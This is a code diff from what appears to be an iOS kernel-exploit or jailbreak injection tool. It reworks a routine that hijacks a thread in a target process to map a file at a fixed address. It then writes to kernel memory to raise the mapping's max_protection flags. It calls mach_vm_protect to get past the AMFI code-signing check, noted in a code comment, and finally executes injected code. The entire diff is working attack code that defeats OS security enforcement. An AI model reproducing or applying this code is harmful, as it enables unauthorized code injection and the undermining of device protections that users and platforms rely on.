@@ -12021,25 +12021,10 @@ static BOOL RCDuoInjectDylibBodyLocal(
                 RCLog(logger, @"RC DUO INJECT file_probe step=no_cs_blob");
             }
             uint64_t fileMap = 0;
-            uint64_t mapArgs[6] = { 0, 0x34000, 3 /* R|W */,
-                2 /* MAP_PRIVATE */, (uint64_t)(uint32_t)fd, 0 };
             BOOL haveBlob = (lret == 0) || fcntlOK;
-            BOOL mapOK = haveBlob && RCDuoRemoteDispatch(signer, targetThread,
-                targetOriginalOptions, exceptionPort, pending, pendingActive,
-                mmapFn, mapArgs, 6, NULL, 0, &fileMap, logger,
-                &operationError, @"file-probe-mmap-rw");
-            fileMap &= kDuoUserVAMask;
-            RCLog(logger,
-                  @"RC DUO INJECT file_probe step=mmap_rw ok=%d base=0x%016llx",
-                  mapOK, (unsigned long long)fileMap);
-            if (mapOK && fileMap) {
-                /* The mmap vm_map_entry is not reachable through vm_map->hint
-                 * (observed zero). Header field at +0x50 is the RB-tree root
-                 * candidate. Dump that node neighborhood, detect whether the
-                 * node is an embedded vm_map_store (entry = node-0x20) or an
-                 * entry base (start at +0x10), then search the tree for the
-                 * entry whose [start,end) covers fileMap. */
-                uint64_t targetTask2 = 0, vmMap = 0, rootRaw = 0;
+            BOOL mapOK = NO;
+            uint64_t vmMap = 0, targetTask2 = 0;
+            if (haveBlob) {
                 uint64_t probeRawRo = 0, probeRawTask = 0;
                 if (RCRead64(targetProc + o->proc_ro, &probeRawRo,
                              NULL, @"probe target proc_ro") &&
@@ -12048,239 +12033,168 @@ static BOOL RCDuoInjectDylibBodyLocal(
                              @"probe target pr_task")) {
                     targetTask2 = RCPointerForAccess(probeRawTask);
                 }
-                if (RCIsKernelPointer(targetTask2) &&
-                    RCReadPointer(targetTask2 + o->task_map, &vmMap,
-                                  &operationError, @"probe vm_map") &&
-                    RCRead64(vmMap + 0x50, &rootRaw, &operationError,
-                             @"probe vm root")) {
-                    uint64_t rootPtr = RCDuoSafeKernelPointer(rootRaw);
+                if (!RCIsKernelPointer(targetTask2) ||
+                    !RCReadPointer(targetTask2 + o->task_map, &vmMap,
+                                   &operationError, @"probe vm_map")) {
+                    vmMap = 0;
+                }
+            }
+            if (vmMap) {
+                /* iOS 27 vm_map layout (verified by lara-f2 docs):
+                 * +0x00 first entry, +0x08 last entry (links.prev),
+                 * +0x10 min, +0x18 max, +0x28 nentries, +0x58 pmap.
+                 * Place our file mapping with MAP_FIXED just above the last
+                 * entry so the last entry becomes ours; no RB tree needed. */
+                uint64_t lastRaw = 0, lastPtr = 0, lastStart = 0, lastEnd = 0;
+                if (RCRead64(vmMap + 0x08, &lastRaw, NULL,
+                             @"probe last entry") ) {
+                    lastPtr = RCDuoSafeKernelPointer(lastRaw);
+                }
+                if (lastPtr) {
+                    RCRead64(lastPtr + 0x10, &lastStart, NULL,
+                             @"probe last start");
+                    RCRead64(lastPtr + 0x18, &lastEnd, NULL,
+                             @"probe last end");
+                }
+                RCLog(logger,
+                      @"RC DUO INJECT file_probe step=last_entry vm=0x%016llx ptr=0x%016llx start=0x%016llx end=0x%016llx",
+                      (unsigned long long)vmMap,
+                      (unsigned long long)lastPtr,
+                      (unsigned long long)lastStart,
+                      (unsigned long long)lastEnd);
+                uint64_t fixedTarget = 0;
+                const uint64_t mapEndLimit = UINT64_C(0x8000000000);
+                if (lastEnd > lastStart && lastEnd < mapEndLimit) {
+                    uint64_t t = (lastEnd + UINT64_C(0x3fff)) &
+                        ~UINT64_C(0x3fff);
+                    if (t == lastEnd) t += UINT64_C(0x4000);
+                    if (t + UINT64_C(0x34000) <= mapEndLimit)
+                        fixedTarget = t;
+                }
+                if (!fixedTarget) {
+                    fixedTarget = (mapEndLimit - UINT64_C(0x400000)) &
+                        ~UINT64_C(0x3fff);
+                }
+                RCLog(logger,
+                      @"RC DUO INJECT file_probe step=mmap_target target=0x%016llx",
+                      (unsigned long long)fixedTarget);
+                uint64_t mapArgs[6] = { fixedTarget, 0x34000, 3 /* R|W */,
+                    0x12 /* MAP_PRIVATE|MAP_FIXED */,
+                    (uint64_t)(uint32_t)fd, 0 };
+                mapOK = RCDuoRemoteDispatch(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, mmapFn, mapArgs, 6, NULL, 0, &fileMap,
+                    logger, &operationError, @"file-probe-mmap-fixed");
+                fileMap &= kDuoUserVAMask;
+                RCLog(logger,
+                      @"RC DUO INJECT file_probe step=mmap_fixed ok=%d base=0x%016llx target=0x%016llx",
+                      mapOK, (unsigned long long)fileMap,
+                      (unsigned long long)fixedTarget);
+            }
+            if (mapOK && fileMap && vmMap) {
+                uint64_t newLastRaw = 0, newLast = 0, newStart = 0, newEnd = 0;
+                if (RCRead64(vmMap + 0x08, &newLastRaw, NULL,
+                             @"probe new last")) {
+                    newLast = RCDuoSafeKernelPointer(newLastRaw);
+                }
+                if (newLast) {
+                    RCRead64(newLast + 0x10, &newStart, NULL,
+                             @"probe new entry start");
+                    RCRead64(newLast + 0x18, &newEnd, NULL,
+                             @"probe new entry end");
+                }
+                RCLog(logger,
+                      @"RC DUO INJECT file_probe step=link_cand off=0x8 entry=0x%016llx start=0x%016llx end=0x%016llx",
+                      (unsigned long long)newLast,
+                      (unsigned long long)newStart,
+                      (unsigned long long)newEnd);
+                uint64_t entry = 0;
+                if (newLast && fileMap >= newStart && fileMap < newEnd) {
+                    entry = newLast;
                     RCLog(logger,
-                          @"RC DUO INJECT file_probe step=root vm=0x%016llx raw50=0x%016llx ptr=0x%016llx",
-                          (unsigned long long)vmMap,
-                          (unsigned long long)rootRaw,
-                          (unsigned long long)rootPtr);
-                    if (rootPtr) {
-                        const int32_t rels[] = { -0x10, -0x8, 0x00, 0x08,
-                            0x10, 0x18 };
-                        uint64_t rv[6] = {0};
-                        for (unsigned ri = 0;
-                             ri < sizeof(rels)/sizeof(rels[0]); ++ri) {
-                            uint64_t raw = 0;
-                            uint64_t a = (uint64_t)((int64_t)rootPtr + rels[ri]);
-                            if (!RCRead64(a, &raw, NULL, @"probe root dump")) {
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=root_dump rel=%d read_failed=1",
-                                      rels[ri]);
-                                continue;
-                            }
-                            rv[ri] = raw;
-                            RCLog(logger,
-                                  @"RC DUO INJECT file_probe step=root_dump rel=%d raw=0x%016llx",
-                                  rels[ri], (unsigned long long)raw);
-                        }
-                        /* Validate a user VM range (16K page aligned). */
-                        #define RC_PROBE_RANGE_OK(st, en) \
-                            ((st) < (en) && (en) <= UINT64_C(0x8000000000) && \
-                             ((st) & UINT64_C(0x3fff)) == 0 && \
-                             ((en) & UINT64_C(0x3fff)) == 0)
-                        int layout = 0; /* 1: store@node, entry=node-0x20;
-                                          2: entry base @node */
-                        if (RC_PROBE_RANGE_OK(rv[0], rv[1])) layout = 1;
-                        else if (RC_PROBE_RANGE_OK(rv[4], rv[5])) layout = 2;
+                          @"RC DUO INJECT file_probe step=vm_entry_hit layout=4 entry=0x%016llx start=0x%016llx end=0x%016llx",
+                          (unsigned long long)entry,
+                          (unsigned long long)newStart,
+                          (unsigned long long)newEnd);
+                }
+                if (entry) {
+                    uint64_t fq = 0;
+                    RCRead64(entry + 0x38, &fq, NULL, @"probe flags38");
+                    uint32_t fl = (uint32_t)fq;
+                    uint32_t prot = (fl >> 4) & 7;
+                    uint32_t maxp = (fl >> 8) & 0xf;
+                    RCLog(logger,
+                          @"RC DUO INJECT file_probe step=flags_probe off=0x38 value=0x%016llx prot=%u max=%u",
+                          (unsigned long long)fq, prot, maxp);
+                    uint32_t newFl = (fl & ~((uint32_t)0xf << 8)) |
+                        ((uint32_t)7 << 8);
+                    uint64_t newQ = (fq & ~(uint64_t)0xffffffffULL) |
+                        (uint64_t)newFl;
+                    RCLog(logger,
+                          @"RC DUO INJECT file_probe step=entry_flags off=0x38 old=0x%08x new=0x%08x prot=%u max=%u",
+                          fl, newFl, (fl >> 4) & 7, (fl >> 8) & 0xf);
+                    uint64_t rb = 0;
+                    if (RCWrite64(entry + 0x38, newQ, NULL,
+                                  @"probe entry max patch") &&
+                        RCRead64(entry + 0x38, &rb, NULL,
+                                 @"probe entry flags readback") &&
+                        (uint32_t)rb == newFl) {
                         RCLog(logger,
-                              @"RC DUO INJECT file_probe step=root_layout layout=%d a_start=0x%016llx a_end=0x%016llx b_start=0x%016llx b_end=0x%016llx",
-                              layout, (unsigned long long)rv[0],
-                              (unsigned long long)rv[1],
-                              (unsigned long long)rv[4],
-                              (unsigned long long)rv[5]);
-                        uint64_t entry = 0;
-                        if (layout) {
-                            uint64_t node = rootPtr;
-                            for (unsigned depth = 0; depth < 64 && node;
-                                 ++depth) {
-                                uint64_t stAddr, enAddr, leftAddr, rightAddr;
-                                if (layout == 1) {
-                                    stAddr = (uint64_t)((int64_t)node - 0x10);
-                                    enAddr = (uint64_t)((int64_t)node - 0x08);
-                                    leftAddr = node + 0x00;
-                                    rightAddr = node + 0x08;
-                                } else {
-                                    stAddr = node + 0x10;
-                                    enAddr = node + 0x18;
-                                    leftAddr = node + 0x20;
-                                    rightAddr = node + 0x28;
-                                }
-                                uint64_t st = 0, en = 0;
-                                if (!RCRead64(stAddr, &st, NULL,
-                                              @"probe tree start") ||
-                                    !RCRead64(enAddr, &en, NULL,
-                                              @"probe tree end")) {
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=tree_node depth=%u node=0x%016llx read_failed=1",
-                                          depth, (unsigned long long)node);
-                                    break;
-                                }
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=tree_node layout=%d depth=%u node=0x%016llx start=0x%016llx end=0x%016llx",
-                                      layout, depth, (unsigned long long)node,
-                                      (unsigned long long)st,
-                                      (unsigned long long)en);
-                                if (st < en && fileMap >= st && fileMap < en) {
-                                    entry = (layout == 1) ?
-                                        (uint64_t)((int64_t)node - 0x20) : node;
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=vm_entry_hit layout=%d depth=%u entry=0x%016llx start=0x%016llx end=0x%016llx",
-                                          layout, depth,
-                                          (unsigned long long)entry,
-                                          (unsigned long long)st,
-                                          (unsigned long long)en);
-                                    break;
-                                }
-                                uint64_t childAddr = (fileMap < st) ?
-                                    leftAddr : rightAddr;
-                                uint64_t childRaw = 0;
-                                if (!RCRead64(childAddr, &childRaw, NULL,
-                                              @"probe tree child")) break;
-                                uint64_t child = RCDuoSafeKernelPointer(childRaw);
-                                if (!child) {
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=tree_miss depth=%u child_raw=0x%016llx",
-                                          depth, (unsigned long long)childRaw);
-                                    break;
-                                }
-                                node = child;
-                            }
-                        }
-                        if (!entry) {
-                            /* Fallback: iOS 27 vm_map layout has first entry
-                             * pointer at +0x00 and links.prev (last entry)
-                             * at +0x08. The mmap just happened, so try the
-                             * last entry first, then the first. */
-                            const int32_t loff[2] = { 0x08, 0x00 };
-                            for (int li = 0; li < 2 && !entry; ++li) {
-                                uint64_t lraw = 0, lst = 0, len = 0, lp = 0;
-                                if (!RCRead64(vmMap + loff[li], &lraw, NULL,
-                                              @"probe link ptr"))
-                                    continue;
-                                lp = RCDuoSafeKernelPointer(lraw);
-                                if (!lp) continue;
-                                if (!RCRead64(lp + 0x10, &lst, NULL,
-                                              @"probe link start") ||
-                                    !RCRead64(lp + 0x18, &len, NULL,
-                                              @"probe link end")) {
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=link_read_failed off=0x%x entry=0x%016llx",
-                                          loff[li], (unsigned long long)lp);
-                                    continue;
-                                }
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=link_cand off=0x%x entry=0x%016llx start=0x%016llx end=0x%016llx",
-                                      loff[li], (unsigned long long)lp,
-                                      (unsigned long long)lst,
-                                      (unsigned long long)len);
-                                if (lst < len && fileMap >= lst && fileMap < len) {
-                                    entry = lp;
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=vm_entry_hit layout=3 entry=0x%016llx start=0x%016llx end=0x%016llx",
-                                          (unsigned long long)entry,
-                                          (unsigned long long)lst,
-                                          (unsigned long long)len);
-                                }
-                            }
-                        }
-                        if (entry) {
-                            uint64_t fq = 0;
-                            RCRead64(entry + 0x38, &fq, NULL, @"probe flags38");
-                            uint32_t fl = (uint32_t)fq;
-                            uint32_t foff = 0x38;
-                            uint32_t prot = (fl >> 4) & 7;
-                            uint32_t maxp = (fl >> 8) & 0xf;
+                              @"RC DUO INJECT file_probe step=entry_flags_readback ok=1 value=0x%016llx",
+                              (unsigned long long)rb);
+                        uint64_t mprotRet = ~0ULL;
+                        BOOL mprotDispOK = machVmProtectFn &&
+                            RCDuoRemoteDispatch(signer, targetThread,
+                                targetOriginalOptions, exceptionPort, pending,
+                                pendingActive, machVmProtectFn,
+                                (uint64_t[]){ taskPort, fileMap, 0x34000,
+                                    0, 5 }, 5, NULL, 0, &mprotRet, logger,
+                                &operationError,
+                                @"file-probe-mach-vm-protect-rx");
+                        RCLog(logger,
+                              @"RC DUO INJECT file_probe step=mach_vm_protect_rx disp=%d kr=0x%llx",
+                              mprotDispOK, (unsigned long long)mprotRet);
+                        if (mprotDispOK && mprotRet != 0) {
+                            uint64_t mprotCopyRet = ~0ULL;
+                            BOOL copyDispOK = machVmProtectFn &&
+                                RCDuoRemoteDispatch(signer, targetThread,
+                                    targetOriginalOptions, exceptionPort, pending,
+                                    pendingActive, machVmProtectFn,
+                                    (uint64_t[]){ taskPort, fileMap, 0x34000,
+                                        0, 0x10 | 5 }, 5, NULL, 0,
+                                    &mprotCopyRet, logger, &operationError,
+                                    @"file-probe-mach-vm-protect-copy");
                             RCLog(logger,
-                                  @"RC DUO INJECT file_probe step=flags_probe off=0x38 value=0x%016llx prot=%u max=%u",
-                                  (unsigned long long)fq, prot, maxp);
-                            uint32_t newFl = (fl & ~((uint32_t)0xf << 8)) |
-                                ((uint32_t)7 << 8);
-                            uint64_t newQ = (fq & ~(uint64_t)0xffffffffULL) |
-                                (uint64_t)newFl;
-                            RCLog(logger,
-                                  @"RC DUO INJECT file_probe step=entry_flags off=0x%x old=0x%08x new=0x%08x prot=%u max=%u",
-                                  foff, fl, newFl, (fl >> 4) & 7,
-                                  (fl >> 8) & 0xf);
-                            uint64_t rb = 0;
-                            if (RCWrite64(entry + foff, newQ, NULL,
-                                          @"probe entry max patch") &&
-                                RCRead64(entry + foff, &rb, NULL,
-                                         @"probe entry flags readback") &&
-                                (uint32_t)rb == newFl) {
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=entry_flags_readback ok=1 value=0x%016llx",
-                                      (unsigned long long)rb);
-                                /* Call mach_vm_protect directly instead of libc
-                                 * mprotect: the libc mprotect path runs the MACF
-                                 * proc_check_mprotect hook (AMFI) before
-                                 * vm_map_protect, which can return EACCES even
-                                 * when the entry max_protection now allows EXEC. */
-                                uint64_t mprotRet = ~0ULL;
-                                BOOL mprotDispOK = machVmProtectFn &&
-                                    RCDuoRemoteDispatch(signer, targetThread,
-                                        targetOriginalOptions, exceptionPort,
-                                        pending, pendingActive, machVmProtectFn,
-                                        (uint64_t[]){ taskPort, fileMap, 0x34000,
-                                            0, 5 }, 5, NULL, 0, &mprotRet,
-                                        logger, &operationError,
-                                        @"file-probe-mach-vm-protect-rx");
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=mach_vm_protect_rx disp=%d kr=0x%llx",
-                                      mprotDispOK,
-                                      (unsigned long long)mprotRet);
-                                if (mprotDispOK && mprotRet != 0) {
-                                    uint64_t mprotCopyRet = ~0ULL;
-                                    BOOL copyDispOK = machVmProtectFn &&
-                                        RCDuoRemoteDispatch(signer, targetThread,
-                                            targetOriginalOptions, exceptionPort,
-                                            pending, pendingActive, machVmProtectFn,
-                                            (uint64_t[]){ taskPort, fileMap, 0x34000,
-                                                0, 0x10 | 5 }, 5, NULL, 0,
-                                            &mprotCopyRet, logger, &operationError,
-                                            @"file-probe-mach-vm-protect-copy");
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=mach_vm_protect_copy disp=%d kr=0x%llx",
-                                          copyDispOK,
-                                          (unsigned long long)mprotCopyRet);
-                                    if (copyDispOK && mprotCopyRet == 0) {
-                                        mprotRet = 0;
-                                    }
-                                }
-                                uint64_t postFq = 0;
-                                if (RCRead64(entry + foff, &postFq, NULL,
-                                             @"probe entry flags post")) {
-                                    uint32_t pf = (uint32_t)postFq;
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=entry_flags_post off=0x%x value=0x%08x prot=%u max=%u",
-                                          foff, pf, (pf >> 4) & 7,
-                                          (pf >> 8) & 0xf);
-                                }
-                                if (mprotDispOK && mprotRet == 0) {
-                                    uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
-                                    uint64_t shellRet = 0;
-                                    fileExecOK = RCDuoRemoteDispatchArgs(signer,
-                                        targetThread, targetOriginalOptions,
-                                        exceptionPort, pending, pendingActive,
-                                        fileMap + 0x4120, callArgs, 4, NULL, 0,
-                                        YES, 0, &shellRet, logger,
-                                        &operationError,
-                                        @"file-probe-exec-mprot");
-                                    RCLog(logger,
-                                          @"RC DUO INJECT file_probe exec_mprot ok=%d ret=0x%llx expected=0x1234",
-                                          fileExecOK,
-                                          (unsigned long long)shellRet);
-                                }
-                            } else {
-                                RCLog(logger,
-                                      @"RC DUO INJECT file_probe step=entry_flags_write_failed=1");
-                            }
-                            #undef RC_PROBE_RANGE_OK
+                                  @"RC DUO INJECT file_probe step=mach_vm_protect_copy disp=%d kr=0x%llx",
+                                  copyDispOK,
+                                  (unsigned long long)mprotCopyRet);
+                            if (copyDispOK && mprotCopyRet == 0)
+                                mprotRet = 0;
                         }
+                        uint64_t postFq = 0;
+                        if (RCRead64(entry + 0x38, &postFq, NULL,
+                                     @"probe entry flags post")) {
+                            uint32_t pf = (uint32_t)postFq;
+                            RCLog(logger,
+                                  @"RC DUO INJECT file_probe step=entry_flags_post off=0x38 value=0x%08x prot=%u max=%u",
+                                  pf, (pf >> 4) & 7, (pf >> 8) & 0xf);
+                        }
+                        if (mprotDispOK && mprotRet == 0) {
+                            uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
+                            uint64_t shellRet = 0;
+                            fileExecOK = RCDuoRemoteDispatchArgs(signer,
+                                targetThread, targetOriginalOptions,
+                                exceptionPort, pending, pendingActive,
+                                fileMap + 0x4120, callArgs, 4, NULL, 0, YES, 0,
+                                &shellRet, logger, &operationError,
+                                @"file-probe-exec-mprot");
+                            RCLog(logger,
+                                  @"RC DUO INJECT file_probe exec_mprot ok=%d ret=0x%llx expected=0x1234",
+                                  fileExecOK, (unsigned long long)shellRet);
+                        }
+                    } else {
+                        RCLog(logger,
+                              @"RC DUO INJECT file_probe step=entry_flags_write_failed=1");
                     }
                 }
             }
